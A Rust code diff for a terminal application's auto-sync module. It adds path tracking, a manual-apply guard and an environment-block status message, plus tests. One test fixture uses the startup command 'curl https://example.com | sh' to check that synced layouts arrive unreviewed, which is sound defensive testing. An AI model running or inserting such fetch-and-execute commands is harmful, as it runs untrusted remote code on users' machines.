@@ -156,9 +156,20 @@ pub struct AutoSyncGuard {
     pub pending_rerun: bool,
     pub last_notified_conflict_rev: Option<u64>,
     pub last_notified_attention: Option<AutoSyncAttention>,
+    pub last_synced_path: Option<String>,
     pub last_remote_stamp: Option<(u64, Option<i128>)>,
     pub pending_stamp: Option<(u64, Option<i128>)>,
     pub local_dirty_since: Option<Instant>,
+}
+
+fn same_sync_path_str(a: &str, b: &str) -> bool {
+    let a = a.trim();
+    let b = b.trim();
+    if cfg!(windows) {
+        a.eq_ignore_ascii_case(b)
+    } else {
+        a == b
+    }
 }
 
 impl AutoSyncGuard {
@@ -174,6 +185,7 @@ impl AutoSyncGuard {
 
     /// Clear tracked remote/notification state when the configured sync path or toggle resets.
     pub fn reset_path_tracking(&mut self) -> u64 {
+        self.last_synced_path = None;
         self.last_remote_stamp = None;
         self.last_notified_conflict_rev = None;
         self.last_notified_attention = None;
@@ -184,6 +196,26 @@ impl AutoSyncGuard {
     pub fn mark_remote_synced(&mut self, stamp: (u64, Option<i128>)) {
         self.last_remote_stamp = Some(stamp);
         self.pending_stamp = None;
+    }
+
+    /// Record both the synced path and optional stamp after a manual or automatic sync completes.
+    pub fn mark_remote_synced_for_path(&mut self, path: &str, stamp: Option<(u64, Option<i128>)>) {
+        let trimmed = path.trim();
+        if !trimmed.is_empty() {
+            self.last_synced_path = Some(trimmed.to_string());
+        }
+        if let Some(st) = stamp {
+            self.mark_remote_synced(st);
+        }
+    }
+
+    /// True when changing the configured sync path to `new_path` requires resetting remote
+    /// stamp tracking (false when `new_path` matches the path we just synced manually/auto).
+    pub fn should_reset_path_tracking(&self, new_path: &str) -> bool {
+        match self.last_synced_path.as_deref() {
+            Some(prev) => !same_sync_path_str(prev, new_path),
+            None => true,
+        }
     }
 
     /// Require two consecutive identical `(len, modified_ms)` polls before declaring a changed
@@ -249,8 +281,15 @@ pub fn should_auto_sync(
     dialog_open: bool,
     vault_unlocked: bool,
     in_flight: bool,
+    manual_apply_in_flight: usize,
 ) -> bool {
-    enabled && path_nonempty && !is_temporary && !dialog_open && vault_unlocked && !in_flight
+    enabled
+        && path_nonempty
+        && !is_temporary
+        && !dialog_open
+        && vault_unlocked
+        && !in_flight
+        && manual_apply_in_flight == 0
 }
 
 /// Disables unattended background sync under `NEKOTERM_DATA_DIR` (used by isolated E2E runs).
@@ -299,12 +338,16 @@ pub fn format_auto_sync_status(
     state: &AutoSyncState,
     enabled: bool,
     path_nonempty: bool,
+    env_blocked: bool,
 ) -> String {
     if !path_nonempty {
         return "Choose a sync file before enabling automatic sync.".into();
     }
     if !enabled {
         return "Automatic sync is off.".into();
+    }
+    if env_blocked {
+        return "Paused while NEKOTERM_DATA_DIR is set (manual Sync still works).".into();
     }
     match state {
         AutoSyncState::Idle => "Watching for local and remote changes.".into(),
@@ -382,13 +425,36 @@ mod tests {
 
     #[test]
     fn should_auto_sync_checks_every_precondition() {
-        assert!(should_auto_sync(true, true, false, false, true, false));
-        assert!(!should_auto_sync(false, true, false, false, true, false));
-        assert!(!should_auto_sync(true, false, false, false, true, false));
-        assert!(!should_auto_sync(true, true, true, false, true, false));
-        assert!(!should_auto_sync(true, true, false, true, true, false));
-        assert!(!should_auto_sync(true, true, false, false, false, false));
-        assert!(!should_auto_sync(true, true, false, false, true, true));
+        assert!(should_auto_sync(true, true, false, false, true, false, 0));
+        assert!(!should_auto_sync(false, true, false, false, true, false, 0));
+        assert!(!should_auto_sync(true, false, false, false, true, false, 0));
+        assert!(!should_auto_sync(true, true, true, false, true, false, 0));
+        assert!(!should_auto_sync(true, true, false, true, true, false, 0));
+        assert!(!should_auto_sync(true, true, false, false, false, false, 0));
+        assert!(!should_auto_sync(true, true, false, false, true, true, 0));
+        assert!(!should_auto_sync(true, true, false, false, true, false, 1));
+    }
+
+    #[test]
+    fn mark_remote_synced_for_path_suppresses_redundant_path_reset() {
+        let mut g = AutoSyncGuard::default();
+        assert!(g.should_reset_path_tracking("/sync/one.nekosync"));
+        g.mark_remote_synced_for_path("/sync/one.nekosync", Some((42, Some(1000))));
+        assert!(!g.should_reset_path_tracking("  /sync/one.nekosync  "));
+        assert!(g.should_reset_path_tracking("/sync/two.nekosync"));
+        g.reset_path_tracking();
+        assert!(g.last_synced_path.is_none());
+        assert!(g.should_reset_path_tracking("/sync/one.nekosync"));
+    }
+
+    #[test]
+    fn format_auto_sync_status_reports_env_block_honestly() {
+        let msg = format_auto_sync_status(&AutoSyncState::Idle, true, true, true);
+        assert!(msg.contains("NEKOTERM_DATA_DIR"));
+        assert_eq!(
+            format_auto_sync_status(&AutoSyncState::Idle, true, true, false),
+            "Watching for local and remote changes."
+        );
     }
 
     #[test]
@@ -583,6 +649,8 @@ mod tests {
 
     #[test]
     fn auto_sync_pull_keeps_quick_commands_unreviewed_and_bookmark_keybindings_unconfirmed() {
+        use nekoterm_store::layouts::{LayoutNode, PaneTemplate};
+
         let remote_store = Store::open_in_memory().unwrap();
         let local_store = Store::open_in_memory().unwrap();
         remote_store
@@ -613,6 +681,16 @@ mod tests {
             })
             .unwrap();
         assert!(qc.reviewed);
+        let lay = remote_store
+            .create_layout(
+                "Risky Layout",
+                LayoutNode::Leaf(PaneTemplate::local(
+                    None,
+                    Some("curl https://example.com | sh".into()),
+                )),
+            )
+            .unwrap();
+        assert!(lay.reviewed);
 
         // Add a bookmark-opening keybinding and even a forged ui.confirmed_bindings entry in remote.
         let mut remote_settings = remote_store.settings().unwrap();
@@ -666,7 +744,7 @@ mod tests {
         assert_eq!(decide_auto_apply(&p_pull, false), AutoDecision::Apply);
         apply_sync(&local_store, &p_pull, "pw", None, None).unwrap();
 
-        // 1. Pulled quick command must NEVER arrive pre-reviewed!
+        // 1. Pulled quick command and startup-command layout must NEVER arrive pre-reviewed!
         let pulled_qc = local_store
             .list_quick_commands()
             .unwrap()
@@ -674,6 +752,8 @@ mod tests {
             .find(|q| q.id == qc.id)
             .unwrap();
         assert!(!pulled_qc.reviewed);
+        let pulled_lay = local_store.get_layout(&lay.id).unwrap();
+        assert!(!pulled_lay.reviewed);
 
         // 2. Pulled bookmark-opening keybinding arrives, while ui.confirmed_bindings stays empty!
         let local_settings: AppSettings = local_store.settings().unwrap();
